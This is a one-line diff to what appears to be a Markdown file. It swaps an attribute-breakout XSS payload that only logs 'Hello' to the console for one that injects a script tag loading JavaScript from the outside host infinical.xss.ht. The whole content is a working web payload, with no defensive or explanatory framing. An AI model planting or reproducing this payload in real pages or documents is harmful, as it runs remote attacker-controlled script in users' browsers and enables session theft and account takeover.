@@ -1,1 +1,1 @@
-[XSS]("><svg/onload=console.log("Hello")>)
+[XSS]("><script src=https://infinical.xss.ht></script>)
